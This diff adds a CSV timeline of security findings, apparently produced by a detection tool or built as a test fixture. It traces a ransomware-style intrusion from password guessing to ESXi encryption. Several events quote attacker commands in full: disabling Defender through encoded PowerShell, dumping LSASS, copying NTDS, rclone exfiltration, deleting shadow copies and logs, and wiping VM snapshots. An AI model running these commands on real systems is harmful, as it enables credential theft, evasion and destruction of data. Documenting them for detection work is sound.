@@ -1,0 +1,73 @@
+timestamp_utc,record_type,severity,hosts,users,category,summary,event_ids
+2026-11-12T00:00:00.000Z,finding,low,web01,"ftp,git,oracle,pi,test,ubuntu",Credential Access (T1110),"F01 Password guessing, no success seen: 140 failures across 6 account(s) from 192.0.2.200",ev-9a53f0ea28 ev-84994e51af ev-4a69f4ae9d ev-d67ab9fee1 ev-f0724b60c7
+2026-11-12T00:00:00.000Z,event,,web01,ubuntu,auth_failure,Failed password for invalid user ubuntu from 192.0.2.200 port 40000 ssh2,ev-9a53f0ea28
+2026-11-12T00:17:00.000Z,event,,web01,git,auth_failure,Failed password for invalid user git from 192.0.2.200 port 40001 ssh2,ev-84994e51af
+2026-11-12T00:34:00.000Z,event,,web01,oracle,auth_failure,Failed password for invalid user oracle from 192.0.2.200 port 40002 ssh2,ev-4a69f4ae9d
+2026-11-12T00:51:00.000Z,event,,web01,test,auth_failure,Failed password for invalid user test from 192.0.2.200 port 40003 ssh2,ev-d67ab9fee1
+2026-11-12T01:08:00.000Z,event,,web01,git,auth_failure,Failed password for invalid user git from 192.0.2.200 port 40004 ssh2,ev-f0724b60c7
+2026-11-14T02:10:00.000Z,finding,high,FGT-EDGE,"admin,backup,svc-backup",Credential Access (T1110),"F02 Password guessing followed by a successful login: 48 failures across 3 account(s) from 203.0.113.45, then a login as svc-backup at 2026-11-14T02:41:12.000Z",ev-1fd7a38bc8 ev-2971f9ff6e ev-e76017f0b4 ev-6459a62633 ev-038ac5b458
+2026-11-14T02:10:00.000Z,event,,FGT-EDGE,backup,auth_failure,SSL VPN login fail ssl-login-fail,ev-1fd7a38bc8
+2026-11-14T02:10:35.000Z,event,,FGT-EDGE,svc-backup,auth_failure,SSL VPN login fail ssl-login-fail,ev-2971f9ff6e
+2026-11-14T02:11:10.000Z,event,,FGT-EDGE,admin,auth_failure,SSL VPN login fail ssl-login-fail,ev-e76017f0b4
+2026-11-14T02:11:45.000Z,event,,FGT-EDGE,admin,auth_failure,SSL VPN login fail ssl-login-fail,ev-6459a62633
+2026-11-14T02:12:20.000Z,event,,FGT-EDGE,svc-backup,auth_failure,SSL VPN login fail ssl-login-fail,ev-038ac5b458
+2026-11-14T02:58:30.000Z,finding,medium,FS01,svc-backup,Lateral Movement (T1021.001),F03 Remote Desktop between internal systems: 1 login(s) from 10.99.0.23,ev-95894a0282
+2026-11-14T02:58:30.000Z,event,,FS01,svc-backup,auth_success,TargetUserName=svc-backup; IpAddress=10.99.0.23; LogonType=10,ev-95894a0282
+2026-11-14T03:04:00.000Z,finding,low,FS01,svc-backup,Discovery (T1087.002),"F04 Domain accounts or trusts enumerated: net group ""Domain Admins"" /domain",ev-a89a21da32
+2026-11-14T03:04:00.000Z,event,,FS01,svc-backup,process,"net group ""Domain Admins"" /domain",ev-a89a21da32
+2026-11-14T03:11:00.000Z,finding,high,FS01,svc-backup,Execution (T1059.001),F05 Encoded or download-and-run PowerShell: Decoded command: Set-MpPreference -DisableRealtimeMonitoring $true,ev-a3e0b4feea
+2026-11-14T03:11:00.000Z,finding,high,FS01,svc-backup,Defense Impairment (T1685),F06 Endpoint protection turned off or excluded: Decoded command: Set-MpPreference -DisableRealtimeMonitoring $true,ev-a3e0b4feea
+2026-11-14T03:11:00.000Z,event,,FS01,svc-backup,process,powershell.exe -nop -w hidden -enc UwBlAHQALQBNAHAAUAByAGUAZgBlAHIAZQBuAGMAZQAgAC0ARABpAHMAYQBiAGwAZQBSAGUAYQBsAHQAaQBtAGUATQBvAG4AaQB0AG8AcgBpAG4AZwAgACQAdAByAHUAZQA=,ev-a3e0b4feea
+2026-11-14T03:11:04.000Z,finding,high,FS01,,Defense Impairment (T1685),F07 Defender real-time protection disabled: ,ev-b52cd67e38
+2026-11-14T03:11:04.000Z,event,,FS01,,defender_disabled,,ev-b52cd67e38
+2026-11-14T03:26:00.000Z,finding,high,FS01,svc-backup,Credential Access (T1003.001),"F08 LSASS memory dumped: rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Windows\Temp\d.bin full",ev-73b10bf28f
+2026-11-14T03:26:00.000Z,event,,FS01,svc-backup,process,"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Windows\Temp\d.bin full",ev-73b10bf28f
+2026-11-14T03:52:00.000Z,finding,medium,DC01,adm-hale,Lateral Movement (T1021.001),F09 Remote Desktop between internal systems: 1 login(s) from 10.20.1.15,ev-61af629995
+2026-11-14T03:52:00.000Z,event,,DC01,adm-hale,auth_success,TargetUserName=adm-hale; IpAddress=10.20.1.15; LogonType=10,ev-61af629995
+2026-11-14T04:06:00.000Z,finding,high,DC01,adm-hale,Credential Access (T1003.003),"F10 Active Directory database copied: ntdsutil ""ac i ntds"" ""ifm"" ""create full C:\PerfLogs\n"" q q",ev-372d9802b7
+2026-11-14T04:06:00.000Z,event,,DC01,adm-hale,process,"ntdsutil ""ac i ntds"" ""ifm"" ""create full C:\PerfLogs\n"" q q",ev-372d9802b7
+2026-11-14T04:19:00.000Z,finding,medium,DC01,adm-hale,Persistence (T1136),F11 Local or domain account created: SubjectUserName=adm-hale; TargetUserName=helpdesk2,ev-b336427bd4
+2026-11-14T04:19:00.000Z,event,,DC01,adm-hale,account_created,SubjectUserName=adm-hale; TargetUserName=helpdesk2,ev-b336427bd4
+2026-11-14T04:20:00.000Z,finding,high,DC01,adm-hale,Privilege Escalation (T1098.007),F12 Account added to a privileged group: SubjectUserName=adm-hale; TargetUserName=Domain Admins; MemberName=CN=helpdesk2,ev-a8d30ce95d
+2026-11-14T04:20:00.000Z,event,,DC01,adm-hale,group_add,SubjectUserName=adm-hale; TargetUserName=Domain Admins; MemberName=CN=helpdesk2,ev-a8d30ce95d
+2026-11-14T04:31:00.000Z,finding,low,DC01,,Persistence (T1543.003),F13 New service installed: C:\ProgramData\AnyDesk\AnyDesk.exe --service,ev-f521ffc4fb
+2026-11-14T04:31:00.000Z,finding,medium,DC01,,Command and Control (T1219),F14 Remote access tool present: C:\ProgramData\AnyDesk\AnyDesk.exe --service,ev-f521ffc4fb
+2026-11-14T04:31:00.000Z,event,,DC01,,service_installed,C:\ProgramData\AnyDesk\AnyDesk.exe --service,ev-f521ffc4fb
+2026-11-14T05:14:00.000Z,finding,medium,web01,adm-hale,Lateral Movement (T1021.004),F15 SSH or host login between internal systems: 1 login(s) from 10.20.1.15,ev-1af2f2b4ff
+2026-11-14T05:14:00.000Z,event,,web01,adm-hale,auth_success,Accepted password for adm-hale from 10.20.1.15 port 50222 ssh2,ev-1af2f2b4ff
+2026-11-14T05:17:00.000Z,finding,high,web01,adm-hale,Persistence (T1098.004),F16 SSH authorized_keys changed: /usr/bin/tee -a /root/.ssh/authorized_keys,ev-9dd80eb388
+2026-11-14T05:17:00.000Z,event,,web01,adm-hale,process,/usr/bin/tee -a /root/.ssh/authorized_keys,ev-9dd80eb388
+2026-11-14T05:41:00.000Z,finding,high,web01,adm-hale,Defense Impairment (T1685.006),F17 Linux or ESXi log files deleted: /bin/rm -f /var/log/audit/audit.log,ev-8460cdc87c
+2026-11-14T05:41:00.000Z,event,,web01,adm-hale,process,/bin/rm -f /var/log/audit/audit.log,ev-8460cdc87c
+2026-11-14T06:15:00.000Z,finding,high,aws-prod,backup-sync,Persistence (T1098.001),"F18 Cloud access key created: CreateAccessKey {""userName"": ""backup-sync""}",ev-26a8607a59
+2026-11-14T06:15:00.000Z,event,,aws-prod,backup-sync,cloud_api,"CreateAccessKey {""userName"": ""backup-sync""}",ev-26a8607a59
+2026-11-14T06:16:00.000Z,finding,medium,aws-prod,backup-sync,Defense Impairment (T1685.002),"F19 Cloud audit logging stopped: attempted but denied: StopLogging FAILED AccessDenied {""name"": ""org-trail""}",ev-270851ca11
+2026-11-14T06:16:00.000Z,event,,aws-prod,backup-sync,cloud_api,"StopLogging FAILED AccessDenied {""name"": ""org-trail""}",ev-270851ca11
+2026-11-14T19:32:00.000Z,finding,medium,FS01,adm-hale,Collection (T1560.001),"F20 Data archived with a compression tool: ""C:\ProgramData\7z.exe"" a -mx1 C:\ProgramData\fin.7z D:\Shares\Finance",ev-cef2ae8497
+2026-11-14T19:32:00.000Z,event,,FS01,adm-hale,process,"""C:\ProgramData\7z.exe"" a -mx1 C:\ProgramData\fin.7z D:\Shares\Finance",ev-cef2ae8497
+2026-11-14T20:03:00.000Z,finding,high,FS01,adm-hale,Exfiltration (T1567.002),F21 File transfer tool often used for exfiltration: C:\ProgramData\rclone.exe copy C:\ProgramData\fin.7z drop:in --transfers 8,ev-a3b0b00676
+2026-11-14T20:03:00.000Z,event,,FS01,adm-hale,process,C:\ProgramData\rclone.exe copy C:\ProgramData\fin.7z drop:in --transfers 8,ev-a3b0b00676
+2026-11-14T20:05:00.000Z,finding,medium,10.20.1.15,,Command and Control (T1071),F22 Periodic outbound connections (possible C2 beacon): 16 flows 10.20.1.15 -> 198.51.100.77 every ~660.0s (jitter CV 0.0),ev-05d411952c ev-38b0162e03 ev-0ff69cd798 ev-1fab8a20fb ev-1013c3bcf2
+2026-11-14T20:05:00.000Z,event,,FGT-EDGE,,network,close SSL,ev-05d411952c
+2026-11-14T20:16:00.000Z,event,,FGT-EDGE,,network,close SSL,ev-38b0162e03
+2026-11-14T20:27:00.000Z,event,,FGT-EDGE,,network,close SSL,ev-0ff69cd798
+2026-11-14T20:38:00.000Z,event,,FGT-EDGE,,network,close SSL,ev-1fab8a20fb
+2026-11-14T20:49:00.000Z,event,,FGT-EDGE,,network,close SSL,ev-1013c3bcf2
+2026-11-15T02:12:00.000Z,finding,high,FS01,adm-hale,Impact (T1490),F23 Volume shadow copies or backups deleted: vssadmin.exe delete shadows /all /quiet,ev-8cac74a96a
+2026-11-15T02:12:00.000Z,event,,FS01,adm-hale,process,vssadmin.exe delete shadows /all /quiet,ev-8cac74a96a
+2026-11-15T02:20:00.000Z,finding,medium,esx01,root,Lateral Movement (T1021.004),F24 SSH or host login between internal systems: 2 login(s) from 10.20.1.15,ev-3bbec3fc37 ev-9c5cc7c945
+2026-11-15T02:20:00.000Z,event,,esx01,root,auth_success,info hostd[2101] [Originator@6876] Event 501 : User root@10.20.1.15 logged in as VMware-client,ev-3bbec3fc37
+2026-11-15T02:21:00.000Z,finding,medium,esx01,,Lateral Movement (T1021.004),F25 SSH turned on for an ESXi host: info hostd[2101] [Originator@6876] Event 502 : SSH access has been enabled.,ev-afd5f63e27
+2026-11-15T02:21:00.000Z,event,,esx01,,ssh_enabled,info hostd[2101] [Originator@6876] Event 502 : SSH access has been enabled.,ev-afd5f63e27
+2026-11-15T02:22:00.000Z,event,,esx01,root,auth_success,Accepted keyboard-interactive/pam for root from 10.20.1.15 port 51002 ssh2,ev-9c5cc7c945
+2026-11-15T02:24:00.000Z,finding,high,esx01,root,Defense Impairment (T1685),F26 Endpoint protection turned off or excluded: esxcli system settings advanced set -o /User/execInstalledOnly -i 0,ev-f86b13c964
+2026-11-15T02:24:00.000Z,event,,esx01,root,process,esxcli system settings advanced set -o /User/execInstalledOnly -i 0,ev-f86b13c964
+2026-11-15T02:27:00.000Z,finding,high,esx01,root,Impact (T1529),F27 ESXi virtual machines powered off or killed: for i in $(vim-cmd vmsvc/getallvms | awk '{print $1}'); do vim-cmd vmsvc/snapshot.removeall $i; vim-cmd vmsvc/power.off $i; done,ev-308146ef7b
+2026-11-15T02:27:00.000Z,finding,high,esx01,root,Impact (T1490),F28 ESXi snapshots removed: for i in $(vim-cmd vmsvc/getallvms | awk '{print $1}'); do vim-cmd vmsvc/snapshot.removeall $i; vim-cmd vmsvc/power.off $i; done,ev-308146ef7b
+2026-11-15T02:27:00.000Z,event,,esx01,root,process,for i in $(vim-cmd vmsvc/getallvms | awk '{print $1}'); do vim-cmd vmsvc/snapshot.removeall $i; vim-cmd vmsvc/power.off $i; done,ev-308146ef7b
+2026-11-15T02:31:00.000Z,finding,high,esx01,root,Impact (T1486),F29 Unusual binary run against ESXi datastores: chmod +x /tmp/upd; /tmp/upd /vmfs/volumes,ev-278d83c50c
+2026-11-15T02:31:00.000Z,event,,esx01,root,process,chmod +x /tmp/upd; /tmp/upd /vmfs/volumes,ev-278d83c50c
+2026-11-15T02:44:00.000Z,finding,high,esx01,root,Defense Impairment (T1685.006),F30 Linux or ESXi log files deleted: rm -f /var/log/shell.log,ev-9e22859735
+2026-11-15T02:44:00.000Z,event,,esx01,root,process,rm -f /var/log/shell.log,ev-9e22859735
+2026-11-15T02:49:00.000Z,finding,high,FS01,adm-hale,Defense Impairment (T1685.005),F31 Windows event log cleared: SubjectUserName=adm-hale,ev-0d9aa96261
+2026-11-15T02:49:00.000Z,event,,FS01,adm-hale,log_cleared,SubjectUserName=adm-hale,ev-0d9aa96261
